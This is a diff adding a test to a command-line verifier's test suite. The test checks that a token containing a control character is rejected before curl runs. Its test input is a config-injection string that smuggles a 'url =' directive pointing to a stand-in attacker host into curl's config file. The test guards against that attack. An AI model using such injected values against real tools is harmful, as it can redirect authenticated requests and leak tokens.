@@ -286,6 +286,20 @@ describe('gstack-gbrain-mcp-verify', () => {
     expect(r.stderr).toContain('GBRAIN_MCP_TOKEN');
   });
 
+  // Value: protects=a token with a newline cannot add directives (url =, output =) to curl's --config file;
+  //   fails_when=control characters reach the config file; why_new=--config is new; seam=none
+  test('USAGE: a token with a control character exits 2 before curl runs', () => {
+    makeFakeCurl({});
+    const r = spawnSync(VERIFY_BIN, ['https://example.com/mcp'], {
+      env: { ...process.env, PATH: `${fakeBinDir}:${process.env.PATH}`, GBRAIN_MCP_TOKEN: 'x\nurl = "http://evil.invalid"' },
+      encoding: 'utf-8',
+      timeout: 30_000,
+    });
+    expect(r.status).toBe(2);
+    expect(r.stderr).toContain('GBRAIN_MCP_TOKEN contains a control character');
+    expect(fs.readFileSync(curlCallLog, 'utf-8')).toBe('');
+  });
+
   test('USAGE: missing URL arg exits 2', () => {
     makeFakeCurl({});
     const r = spawnSync(VERIFY_BIN, [], {
